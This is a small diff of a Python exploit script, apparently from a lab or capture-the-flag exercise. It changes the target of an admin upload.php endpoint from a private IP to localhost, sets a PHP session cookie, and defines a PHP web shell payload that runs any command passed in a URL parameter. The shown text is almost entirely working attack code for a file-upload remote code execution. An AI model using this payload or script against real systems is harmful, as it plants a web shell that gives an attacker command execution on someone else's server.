@@ -1,6 +1,6 @@
 import requests
 
-url = "http://172.20.10.7/admin/upload.php"
+url = "http://localhost/admin/upload.php"
 cookies = {"PHPSESSID": "c89979da0e8086cac8d46e085a5c3b17"}
 
 payload = '<?php system($_GET["cmd"]); ?>'
